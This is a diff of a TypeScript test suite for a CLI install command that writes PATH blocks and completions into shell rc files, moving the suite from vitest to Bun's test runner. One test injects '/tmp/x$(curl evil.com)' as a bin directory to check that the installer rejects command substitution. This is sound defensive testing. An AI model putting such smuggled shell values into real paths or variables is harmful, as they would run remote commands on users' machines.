@@ -1,7 +1,8 @@
+import { stubEnv } from 'test/__utils__/test-state';
 import path from 'node:path';
 import { Writable } from 'node:stream';
-import { beforeEach, vi } from 'vitest';
-import { describe, expect, layer } from '@effect/vitest';
+import { beforeEach, vi } from 'bun:test';
+import { describe, expect, layer } from '@voila.dev/effect-bun-test';
 import { Effect, Exit } from 'effect';
 import * as FileSystem from 'effect/FileSystem';
 import { NodeOs } from 'src/services/node-os';
@@ -63,7 +64,7 @@ const expectNoTmpLitter = (fs: FileSystem.FileSystem, targetPath: string) =>
     expect(entries.filter(name => name.includes('.composio-tmp'))).toEqual([]);
   });
 
-// NOTE: `@effect/vitest`'s `layer(...)` builds one shared TestLive instance
+// NOTE: `layer(...)` builds one shared TestLive instance
 // (home dir, MockConsole buffer, etc.) for every `it.effect` nested inside a
 // single call. Sharing is only safe when a later test doesn't read state a
 // prior test mutated (MockConsole output, rc files under the shared home
@@ -75,11 +76,11 @@ const expectNoTmpLitter = (fs: FileSystem.FileSystem, targetPath: string) =>
 
 describe('CLI: composio install', () => {
   beforeEach(() => {
-    // vitest.config.ts sets `unstubEnvs: true`, so every `vi.stubEnv` call
+    // The Bun preload restores environment stubs after each test, so every `stubEnv` call
     // below is automatically reverted after each test — no manual save/restore.
-    vi.stubEnv('PATH', SAFE_PATH);
-    vi.stubEnv('COMPOSIO_BIN_DIR', '');
-    vi.stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', undefined);
+    stubEnv('PATH', SAFE_PATH);
+    stubEnv('COMPOSIO_BIN_DIR', '');
+    stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', undefined);
     capturedStdout.chunks.length = 0;
     capturedStderr.chunks.length = 0;
   });
@@ -89,9 +90,9 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates .zshrc with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           // A direct invocation (no installer origin) keeps the restart hint.
-          vi.stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', '');
+          stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', '');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -120,7 +121,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           const rcPath = path.join(os.homedir, '.zshrc');
           const managedPath = path.join(os.homedir, '.managed-zshrc');
@@ -144,7 +145,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates .bashrc with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -169,7 +170,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] .bash_profile is created alongside .bashrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -195,7 +196,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const profilePath = path.join(os.homedir, '.profile');
@@ -226,7 +227,7 @@ describe('CLI: composio install', () => {
           Effect.gen(function* () {
             const os = yield* NodeOs;
             const fs = yield* FileSystem.FileSystem;
-            vi.stubEnv('SHELL', '/bin/bash');
+            stubEnv('SHELL', '/bin/bash');
 
             const bashProfilePath = path.join(os.homedir, '.bash_profile');
             yield* fs.writeFileString(bashProfilePath, '# existing login config\n');
@@ -255,7 +256,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
           yield* fs.writeFileString(bashProfilePath, '# private login config\n');
@@ -277,7 +278,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           const bashLoginPath = path.join(os.homedir, '.bash_login');
           yield* fs.writeFileString(bashLoginPath, '# existing login config\n');
@@ -305,7 +306,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
           const bashLoginPath = path.join(os.homedir, '.bash_login');
@@ -329,7 +330,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           const bashrcPath = path.join(os.homedir, '.bashrc');
           const bashProfilePath = path.join(os.homedir, '.bash_profile');
@@ -354,7 +355,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] creates config.fish with PATH only by default', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/usr/bin/fish');
+          stubEnv('SHELL', '/usr/bin/fish');
 
           yield* install();
 
@@ -376,7 +377,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes PATH block and installs completions', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           yield* install({ completions: true });
 
@@ -402,7 +403,7 @@ describe('CLI: composio install', () => {
         () =>
           Effect.gen(function* () {
             const os = yield* NodeOs;
-            vi.stubEnv('SHELL', '/usr/bin/fish');
+            stubEnv('SHELL', '/usr/bin/fish');
 
             yield* install({ completions: true });
 
@@ -441,7 +442,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/usr/bin/fish');
+          stubEnv('SHELL', '/usr/bin/fish');
 
           const configPath = path.join(os.homedir, '.config', 'fish', 'config.fish');
           const completionPath = path.join(
@@ -476,7 +477,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] keeps config.fish and composio.fish idempotent', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/usr/bin/fish');
+          stubEnv('SHELL', '/usr/bin/fish');
 
           yield* install({ completions: true });
           yield* install({ completions: true });
@@ -512,7 +513,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes PATH block but skips completions', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           yield* install();
 
@@ -536,7 +537,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] does not duplicate entries', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           // Run install twice
           yield* install({ completions: true });
@@ -564,7 +565,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           // Pre-populate .zshrc with a managed block that is already current.
@@ -595,7 +596,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -627,7 +628,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -654,7 +655,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -690,7 +691,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -721,7 +722,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -762,7 +763,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.bashrc');
@@ -798,7 +799,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           const rcPath = path.join(os.homedir, '.zshrc');
           yield* fs.writeFileString(
@@ -824,7 +825,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const bashrcPath = path.join(os.homedir, '.bashrc');
@@ -861,7 +862,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           // A directory at the rc path makes the final rename(file, dir) fail
           // after the temp file was already written.
@@ -882,8 +883,8 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] keeps the Updated status line but suppresses the restart hint', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'installer');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'installer');
 
           yield* install();
 
@@ -902,8 +903,8 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'installer');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'installer');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const rcPath = path.join(os.homedir, '.zshrc');
@@ -926,8 +927,8 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] the restart hint still prints', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'agent');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_CLI_INVOCATION_ORIGIN', 'agent');
 
           yield* install();
 
@@ -944,7 +945,7 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] shows manual setup instructions', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '');
+          stubEnv('SHELL', '');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -965,9 +966,9 @@ describe('CLI: composio install', () => {
       it.effect('[Then] reports already on PATH instead of asking for manual setup', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '');
+          stubEnv('SHELL', '');
           const binDir = expectedRuntimeBinDir();
-          vi.stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
+          stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install();
 
@@ -989,7 +990,7 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive({ terminalUI: capturedStderrUI }))(it => {
       it.effect('[Then] still reports the rc file and how to reload the shell', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           yield* install();
 
@@ -1003,7 +1004,7 @@ describe('CLI: composio install', () => {
 
       it.effect('[Then] still shows manual setup instructions for an unknown shell', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '');
+          stubEnv('SHELL', '');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -1021,7 +1022,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes ~/.zshrc, not ~/.bashrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           yield* install({ shell: 'zsh' });
 
@@ -1039,7 +1040,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           yield* cli(['install', '--shell', 'zsh']);
 
@@ -1067,7 +1068,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
 
           yield* cli(['install', '--completions', '--no-completions']);
 
@@ -1085,7 +1086,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* cli(['install', '--shell', 'bash', '--completions']);
@@ -1104,7 +1105,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes ~/.bashrc, not ~/.zshrc', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           yield* install({ shell: 'bash' });
 
@@ -1121,7 +1122,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] writes config.fish', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '');
+          stubEnv('SHELL', '');
 
           yield* install({ shell: 'fish' });
 
@@ -1138,9 +1139,9 @@ describe('CLI: composio install', () => {
       it.effect('[Then] still writes the requested shell, and re-running stays idempotent', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const binDir = expectedRuntimeBinDir();
-          vi.stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
+          stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install({ shell: 'zsh' });
           yield* install({ shell: 'zsh' });
@@ -1159,9 +1160,9 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the rc file is still written, since a transient $PATH proves nothing', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const binDir = expectedRuntimeBinDir();
-          vi.stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
+          stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           yield* install();
 
@@ -1184,9 +1185,9 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/bash');
+          stubEnv('SHELL', '/bin/bash');
           const binDir = expectedRuntimeBinDir();
-          vi.stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
+          stubEnv('PATH', `${SAFE_PATH}:${binDir}`);
 
           // Simulate a prior `composio install` run that already configured .bashrc.
           const bashrcPath = path.join(os.homedir, '.bashrc');
@@ -1214,8 +1215,8 @@ describe('CLI: composio install', () => {
       it.effect('[Then] --shell zsh writes a PATH line for the custom directory', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/bash');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
+          stubEnv('SHELL', '/bin/bash');
+          stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
 
           yield* install({ shell: 'zsh' });
 
@@ -1233,8 +1234,8 @@ describe('CLI: composio install', () => {
       it.effect('[Then] it is treated as unset, not as a literal bin dir', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '   ');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', '   ');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -1252,8 +1253,8 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the surrounding whitespace is trimmed before it is used', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '  /custom/bin  ');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', '  /custom/bin  ');
 
           yield* install();
 
@@ -1271,7 +1272,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           const localBinDir = path.join(os.homedir, '.local', 'bin');
           const localBinComposio = path.join(localBinDir, 'composio');
@@ -1294,7 +1295,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           const execDir = path.join(os.homedir, '.composio-dist');
           const execFile = path.join(execDir, 'composio');
@@ -1321,7 +1322,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           const localBinDir = path.join(os.homedir, '.local', 'bin');
@@ -1344,8 +1345,8 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', '/custom/bin');
 
           const localBinDir = path.join(os.homedir, '.local', 'bin');
           const localBinComposio = path.join(localBinDir, 'composio');
@@ -1367,7 +1368,7 @@ describe('CLI: composio install', () => {
       it.effect('[Then] the PATH line targets the real binary directory', () =>
         Effect.gen(function* () {
           const os = yield* NodeOs;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
           const expectedBinDir = expectedRuntimeBinDir();
 
           yield* install();
@@ -1384,8 +1385,8 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] aborts with an error', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '/tmp/x$(curl evil.com)');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', '/tmp/x$(curl evil.com)');
 
           const error = yield* install().pipe(Effect.flip);
           expect(error).toBeInstanceOf(ShellSetupAbortError);
@@ -1404,8 +1405,8 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] aborts instead of persisting a relative PATH entry', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', './bin');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', './bin');
 
           const error = yield* install().pipe(Effect.flip);
           expect(error).toBeInstanceOf(ShellSetupAbortError);
@@ -1422,8 +1423,8 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive())(it => {
       it.effect('[Then] aborts instead of persisting multiple PATH entries', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
-          vi.stubEnv('COMPOSIO_BIN_DIR', '/custom/bin:/tmp/extra');
+          stubEnv('SHELL', '/bin/zsh');
+          stubEnv('COMPOSIO_BIN_DIR', '/custom/bin:/tmp/extra');
 
           const error = yield* install().pipe(Effect.flip);
           expect(error).toBeInstanceOf(ShellSetupAbortError);
@@ -1443,7 +1444,7 @@ describe('CLI: composio install', () => {
         Effect.gen(function* () {
           const os = yield* NodeOs;
           const fs = yield* FileSystem.FileSystem;
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           yield* install();
 
@@ -1458,7 +1459,7 @@ describe('CLI: composio install', () => {
     layer(InstallTestLive({ execPath: '/tmp/we`ird/composio' }))(it => {
       it.effect('[Then] reports an origin-neutral error', () =>
         Effect.gen(function* () {
-          vi.stubEnv('SHELL', '/bin/zsh');
+          stubEnv('SHELL', '/bin/zsh');
 
           const error = yield* install().pipe(Effect.flip);
           expect(error).toBeInstanceOf(ShellSetupAbortError);
